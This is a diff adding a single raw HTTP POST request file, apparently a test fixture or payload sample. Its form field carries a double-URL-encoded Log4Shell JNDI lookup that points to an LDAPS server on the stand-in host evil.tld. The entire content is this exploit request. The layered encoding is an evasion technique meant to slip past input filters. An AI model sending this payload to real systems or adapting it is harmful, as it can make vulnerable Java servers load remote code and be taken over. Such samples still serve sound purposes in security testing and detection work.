@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 69
+Connection: close
+
+id=%2524%257Bjndi%253Aldaps%253A%252F%252Fevil.tld%253A636%252Fa%257D
